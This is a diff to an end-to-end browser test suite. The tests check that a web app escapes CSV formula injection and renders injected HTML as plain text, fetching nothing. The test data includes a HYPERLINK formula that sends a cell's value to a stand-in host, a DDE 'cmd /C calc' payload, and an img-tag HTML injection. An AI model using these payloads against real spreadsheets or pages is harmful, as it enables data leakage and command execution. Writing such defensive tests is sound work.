@@ -111,5 +111,22 @@ await expecting(/ignored a message: tables/, async () => {
   check(text === `"'=HYPERLINK(""http://x.example/?""&A1)",'+1+cmd|' /C calc'!A0,'-2+3,'@SUM(1),'\t=1\n-2.5,-,+4e-3,a=b,-7`, "a word that would be a formula is saved as a word, a number and any other as it is", text);
 }
 
+// ---- its words: markup in every text it may send is read as it is written, and makes no element of the page's
+{
+  const X = '<img class=made src=https://x.example/a.png>', at = { x: 5, y: 5 }, asked = [];
+  page.on("request", (r) => { if (r.url().includes("x.example")) asked.push(r.url()); });
+  await says(tasks, "tasks.list", { tasks: [{ key: X, name: X, title: X }], unticks: true, items: true });
+  for (const [kind, p] of [["tasks.count", { key: X, did: 1, of: 2, shown: X }], ["tasks.open", { key: X }], ["tasks.steps", { key: X, steps: [{ key: X, name: X, said: X, done: true }], now: X }],
+    ["tasks.tools", { tools: { back: true, options: { title: X, menu: [{ key: X, label: X }] } } }], ["tasks.ready", { on: true, state: "part", title: X }], ["status", { text: X }], ["memory", { rows: [{ name: X, what: X, size: 9 }] }],
+    ["step", { key: X, done: true }], ["area.map", { map: { n: 1, now: 0, areas: [{ mark: "done", title: X }] } }], ["help", { by: { ...at, w: 9, h: 9 }, text: X, now: true }], ["menu", { at, items: [{ label: X, why: X }, { note: X }] }]]) await says(tasks, kind, p);
+  await says(sums, "summary", { summary: { over: X, rows: [{ measurement: X, unit: X, value: X }] } });
+  await says(sums, "tables", { tables: [{ key: X, label: X, suffix: "_a.csv" }, { key: "b", label: X, suffix: "_b.csv" }] });
+  const words = () => look(page, () => ({ made: document.querySelectorAll(".made").length, said: [...document.querySelectorAll("#gt-tasks, #status, [role=menu], [popover]")].filter((e) => e.textContent.includes('<img class=made')).length }));
+  const now = await words();
+  check(now.said >= 3 && !now.made, "a study's words are shown as they are written, in its tasks, the status line and its menus", now);
+  await page.keyboard.press("Escape"); await page.click("#analysis-dl");
+  check(!(await words()).made && !asked.length, "and in the list of downloads; and nothing in them was fetched", [await words(), asked]);
+}
+
 await page.context().close();
 await done();
